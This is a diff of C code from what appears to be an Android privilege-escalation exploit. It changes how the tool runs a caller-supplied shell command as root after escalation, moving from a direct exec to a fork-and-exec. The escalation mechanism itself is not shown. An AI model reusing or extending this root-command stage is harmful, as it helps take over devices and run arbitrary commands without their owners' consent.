@@ -1093,21 +1093,27 @@ int main(int argc, char **argv)
             show_ids("after-r3");
         }
 
-        /* If a command is given as argv[2], exec it as root.
-         * Uses absolute path (argv[2] is the full command string) to avoid
-         * PATH races.  Example:
-         *   gl12-umi rootd3 "id > /data/local/tmp/rootid.txt"
-         *   gl12-umi rootd3 "/system/bin/sh -c 'id'"
+        /* If a command is given as argv[2], run it as root.
+         * Uses fork+execvp to avoid replacing this process (which would
+         * lose the redirected stdout/stderr).  The child inherits root
+         * credentials from the parent after r3-verified.
          */
         if (argc > 2) {
             mark("exec-root-cmd");
             printf("[+] exec: %s\n", argv[2]);
-            /* Split argv[2] by shell — use /system/bin/sh -c */
-            execl("/system/bin/sh", "sh", "-c", argv[2], (char *)NULL);
-            /* If execl fails, try execvp as fallback */
-            execvp(argv[2], (char *[]) { argv[2], NULL });
-            perror("[!] exec failed");
-            mark("exec-failed");
+            pid_t pid = fork();
+            if (pid == 0) {
+                /* Child: exec via sh -c (handles redirects, pipes, etc.) */
+                execl("/system/bin/sh", "sh", "-c", argv[2], (char *)NULL);
+                _exit(127);
+            } else if (pid > 0) {
+                /* Parent: wait for child */
+                int status;
+                waitpid(pid, &status, 0);
+                markf("exec-ret=%d", WEXITSTATUS(status));
+            } else {
+                mark("fork-failed");
+            }
         }
 
         printf("[+] ROOT ACQUIRED\n");
